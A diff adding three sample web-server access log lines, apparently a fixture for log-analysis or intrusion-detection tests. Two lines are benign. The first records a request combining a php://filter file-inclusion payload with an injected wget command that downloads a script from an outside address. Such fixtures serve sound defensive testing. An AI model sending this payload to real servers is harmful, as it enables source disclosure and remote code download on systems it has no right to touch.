@@ -1,0 +1,3 @@
+www.example.org:443 203.0.113.110 - - [20/Dec/2026:11:20:00 +0100] "GET /index.php?page=php://filter/convert.base64-encode/resource=index&cmd=;wget%20http://203.0.113.9/x.sh HTTP/1.1" 200 2048 "-" "Mozilla/5.0"
+www.example.org:443 198.51.100.22 - - [20/Dec/2026:11:20:01 +0100] "GET /about HTTP/1.1" 200 4096 "-" "Mozilla/5.0"
+www.example.org:443 203.0.113.111 - bob [20/Dec/2026:11:20:02 +0100] "GET /private/ HTTP/1.1" 401 381 "-" "Mozilla/5.0"
